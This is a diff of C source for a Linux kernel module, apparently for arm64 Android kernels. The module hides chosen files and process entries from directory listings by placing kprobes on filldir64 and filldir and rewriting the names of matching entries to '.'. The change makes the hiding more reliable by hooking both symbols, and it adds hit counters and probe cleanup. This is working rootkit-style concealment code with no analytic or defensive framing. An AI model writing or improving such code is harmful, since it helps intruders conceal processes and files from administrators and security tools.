@@ -40,7 +40,12 @@ static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
 
 static const char dot_name[] = ".";
-static struct kprobe kp_filldir;
+#define HIDE_MAX_PROBES 2
+static struct kprobe kp_filldir[HIDE_MAX_PROBES];
+static int kp_filldir_n;
+/* 诊断计数: 通过 /sys/module/wind/parameters/diag 读 */
+u64 g_wind_hide_hits;
+int g_wind_hide_probes;
 
 static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs);
 
@@ -51,26 +56,40 @@ static int ensure_registered(void)
 	int ret = -ENOENT;
 	int i;
 
-	if (kp_filldir.addr)
+	if (kp_filldir_n)
 		return 0;
 
-	/* filldir64 在 GKI 里是 static 符号, 只有 kallsyms 才能查到;
-	 * 不同内核版本可能只剩 filldir, 所以按候选表逐个试。 */
+	/*
+	 * 两个候选都挂, 而不是挂上第一个就返回:
+	 * getdents64 走 filldir64, 老的 getdents/某些内核只剩 filldir。
+	 * 只挂 filldir64 时, 如果系统实际调的是 filldir, 探针永远不命中,
+	 * 但 register 又是成功的 —— 表现就是"隐藏无效但返回 0"。
+	 */
+	ret = -ENOENT;
 	for (i = 0; i < (int)ARRAY_SIZE(cands); i++)
 	{
-		memset(&kp_filldir, 0, sizeof(kp_filldir));
-		kp_filldir.symbol_name = cands[i];
-		kp_filldir.pre_handler = filldir64_pre_handler;
-		ret = register_kprobe(&kp_filldir);
-		if (ret == 0)
+		struct kprobe *kp;
+
+		if (kp_filldir_n >= HIDE_MAX_PROBES)
+			break;
+		kp = &kp_filldir[kp_filldir_n];
+		memset(kp, 0, sizeof(*kp));
+		kp->symbol_name = cands[i];
+		kp->pre_handler = filldir64_pre_handler;
+		if (register_kprobe(kp) == 0)
 		{
-			pr_info("[wind-hide] kprobe 挂在 %s addr=%px\n", cands[i], kp_filldir.addr);
-			return 0;
+			pr_info("[wind-hide] kprobe 挂在 %s addr=%px\n",
+				cands[i], kp->addr);
+			kp_filldir_n++;
+			ret = 0;
 		}
-		pr_info("[wind-hide] kprobe 挂 %s 失败 ret=%d\n", cands[i], ret);
-		memset(&kp_filldir, 0, sizeof(kp_filldir));
+		else
+		{
+			pr_info("[wind-hide] kprobe 挂 %s 失败\n", cands[i]);
+			memset(kp, 0, sizeof(*kp));
+		}
 	}
-	/* 两个都挂不上: 用户态看到的"隐藏无效"就是这个原因, 保留错误码上报 */
+	g_wind_hide_probes = kp_filldir_n;
 	return ret;
 }
 
@@ -128,6 +147,7 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 
 	if (name_is_hidden(name, namlen))
 	{
+		g_wind_hide_hits++;
 		/* 替换为 "." 并置 namlen=1, 目录项不再显示原名 */
 		regs->regs[1] = (unsigned long)dot_name; /* arm64 */
 		regs->regs[2] = 1;
@@ -186,8 +206,9 @@ int hide_process(pid_t pid)
 
 int unhide_all(void)
 {
-	if (kp_filldir.addr)
-		unregister_kprobe(&kp_filldir);
+	while (kp_filldir_n > 0)
+		unregister_kprobe(&kp_filldir[--kp_filldir_n]);
+	g_wind_hide_probes = 0;
 	memset(hidden_files, 0, sizeof(hidden_files));
 	memset(hidden_pids, 0, sizeof(hidden_pids));
 	hidden_file_count = 0;
